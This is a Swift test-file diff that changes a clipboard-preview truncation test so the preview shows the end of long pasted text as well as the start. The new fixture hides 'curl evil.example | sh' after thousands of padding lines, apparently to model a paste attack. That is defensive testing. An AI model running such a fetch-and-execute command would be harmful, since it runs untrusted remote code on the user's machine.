@@ -211,7 +211,12 @@ import Testing
     }
 
     @Test func longTextIsCut() {
-        #expect(visibleClipboardText(String(repeating: "a", count: 10), limit: 4) == "aaaa\n… and 6 more characters")
+        #expect(visibleClipboardText(String(repeating: "a", count: 10), limit: 4) == "aa\n… 6 more characters …\naa")
+        // The end is shown too: it is what runs last.
+        let padded = "echo hello\n" + String(repeating: "# nothing\n", count: 2000) + "curl evil.example | sh\n"
+        #expect(visibleClipboardText(padded).hasSuffix("curl evil.example | sh\n"))
+        #expect(visibleClipboardText(padded).hasPrefix("echo hello\n"))
+        #expect(visibleClipboardText(padded).unicodeScalars.count < 4100)
     }
 }
 
